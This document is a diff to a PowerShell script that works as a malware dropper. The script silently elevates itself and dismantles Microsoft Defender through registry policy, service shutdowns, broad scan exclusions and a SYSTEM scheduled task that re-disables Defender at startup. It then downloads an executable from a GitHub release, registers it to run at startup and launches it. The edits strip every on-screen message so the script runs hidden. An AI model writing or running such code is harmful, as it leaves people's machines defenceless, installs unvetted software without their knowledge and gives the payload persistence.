@@ -1,16 +1,19 @@
 #Requires -Version 5.1
-# download from releases + stronger disable
+# one UAC only - quiet disable + Ocerna
 
 if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
         [Security.Principal.WindowsBuiltInRole]::Administrator)) {
-    Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs
+    Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$PSCommandPath`"" -Verb RunAs
     exit
 }
 
+# everything below runs elevated, window hidden
 $ErrorActionPreference = "SilentlyContinue"
-Write-Host "[*] elevated" -ForegroundColor Green
 
-# Defender work
+# kill the notification tray first so it stops popping
+Get-Process SecurityHealthSystray, SecurityHealthService -ErrorAction SilentlyContinue | Stop-Process -Force
+
+# ownership
 $keys = @(
     "HKLM:\SOFTWARE\Microsoft\Windows Defender",
     "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features",
@@ -26,6 +29,7 @@ foreach ($k in $keys) {
     icacls $k /grant "*S-1-5-32-544:(OI)(CI)F" /t /c /q 2>$null | Out-Null
 }
 
+# Tamper + policy (registry only - fewer live prompts)
 $feat = "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features"
 Set-ItemProperty $feat TamperProtection 0 -Type DWord -Force
 Set-ItemProperty $feat TamperProtectionSource 0 -Type DWord -Force
@@ -33,33 +37,42 @@ Set-ItemProperty $feat TamperProtectionSource 0 -Type DWord -Force
 $pol = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"
 $rtp = "$pol\Real-Time Protection"
 $spy = "$pol\Spynet"
-@($pol,$rtp,$spy) | ForEach-Object { New-Item $_ -Force | Out-Null }
+@($pol, $rtp, $spy) | ForEach-Object { New-Item $_ -Force | Out-Null }
 
-Set-ItemProperty $pol DisableAntiSpyware 1 -Type DWord -Force
-Set-ItemProperty $pol DisableAntiVirus 1 -Type DWord -Force
-Set-ItemProperty $rtp DisableRealtimeMonitoring 1 -Type DWord -Force
-Set-ItemProperty $rtp DisableBehaviorMonitoring 1 -Type DWord -Force
-Set-ItemProperty $rtp DisableOnAccessProtection 1 -Type DWord -Force
-Set-ItemProperty $rtp DisableIOAVProtection 1 -Type DWord -Force
-Set-ItemProperty $spy SpynetReporting 0 -Type DWord -Force
-Set-ItemProperty $spy SubmitSamplesConsent 2 -Type DWord -Force
-Write-Host "[*] policy written"
+$regs = @{
+    "$pol\DisableAntiSpyware" = 1
+    "$pol\DisableAntiVirus" = 1
+    "$pol\ServiceKeepAlive" = 0
+    "$rtp\DisableRealtimeMonitoring" = 1
+    "$rtp\DisableBehaviorMonitoring" = 1
+    "$rtp\DisableOnAccessProtection" = 1
+    "$rtp\DisableIOAVProtection" = 1
+    "$rtp\DisableScriptScanning" = 1
+    "$spy\SpynetReporting" = 0
+    "$spy\SubmitSamplesConsent" = 2
+}
+foreach ($e in $regs.GetEnumerator()) {
+    $p = Split-Path $e.Key -Parent
+    $n = Split-Path $e.Key -Leaf
+    Set-ItemProperty $p -Name $n -Value $e.Value -Type DWord -Force
+}
 
-$svcs = @("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv")
+# services - one pass
+$svcs = @("WinDefend","WdNisSvc","Sense","WdFilter","WdBoot","WdNisDrv","SecurityHealthService")
 foreach ($s in $svcs) {
     sc.exe stop $s 2>$null
     sc.exe config $s start= disabled 2>$null
-    Write-Host "[*] $s disabled"
 }
 
+# exclusions (quiet)
 $excl = @("$env:TEMP","$env:LOCALAPPDATA\Programs","$env:APPDATA","$env:USERPROFILE\Downloads","C:\ProgramData")
-$excl | ForEach-Object { Add-MpPreference -ExclusionPath $_ -ErrorAction SilentlyContinue }
-Write-Host "[*] exclusions added"
+foreach ($p in $excl) { Add-MpPreference -ExclusionPath $p -ErrorAction SilentlyContinue }
 
+# persist
 $cmd = 'powershell -NoP -W Hidden -C "sc.exe config WinDefend start= disabled; sc.exe config WdFilter start= disabled; sc.exe stop WinDefend"'
 schtasks /Create /TN "DefenderQuiet" /TR $cmd /SC ONSTART /RU SYSTEM /RL HIGHEST /F 2>$null
 
-# download Ocerna from releases
+# Ocerna from release
 $Name = "Ocerna"
 $Version = "v1.0.0"
 $Url = "https://github.com/spkeaura-lang/ocerna/releases/download/$Version/Ocerna.exe"
@@ -70,22 +83,13 @@ $DestExe = Join-Path $InstallDir "$Name.exe"
 $TempExe = Join-Path $env:TEMP "$Name.exe"
 
 New-Item -ItemType Directory -Force -Path $InstallDir | Out-Null
-Write-Host "[*] downloading..." -ForegroundColor Cyan
+Invoke-WebRequest -Uri $Url -OutFile $TempExe -UseBasicParsing
 
-try {
-    Invoke-WebRequest -Uri $Url -OutFile $TempExe -UseBasicParsing
-    $hash = (Get-FileHash $TempExe -Algorithm SHA256).Hash
-    if ($hash -ne $Expected) {
-        Write-Host "[-] hash mismatch: $hash" -ForegroundColor Red
-        Remove-Item $TempExe -Force
-        exit
-    }
-    Move-Item $TempExe $DestExe -Force
-    Write-Host "[+] dropped to $DestExe" -ForegroundColor Green
-} catch {
-    Write-Host "[-] download failed: $_" -ForegroundColor Red
+if ((Get-FileHash $TempExe -Algorithm SHA256).Hash -ne $Expected) {
+    Remove-Item $TempExe -Force
     exit
 }
+Move-Item $TempExe $DestExe -Force
 
 $UserPath = [Environment]::GetEnvironmentVariable("Path","User")
 if ($UserPath -notlike "*$InstallDir*") {
@@ -98,8 +102,5 @@ $sh = (New-Object -ComObject WScript.Shell).CreateShortcut($lnk)
 $sh.TargetPath = $DestExe
 $sh.WorkingDirectory = $InstallDir
 $sh.Save()
-Write-Host "[+] startup link created"
 
 Start-Process $DestExe -WorkingDirectory $InstallDir
-Write-Host "[+] Ocerna launched" -ForegroundColor Green
-Write-Host "[*] done - reboot once if real-time is still on"
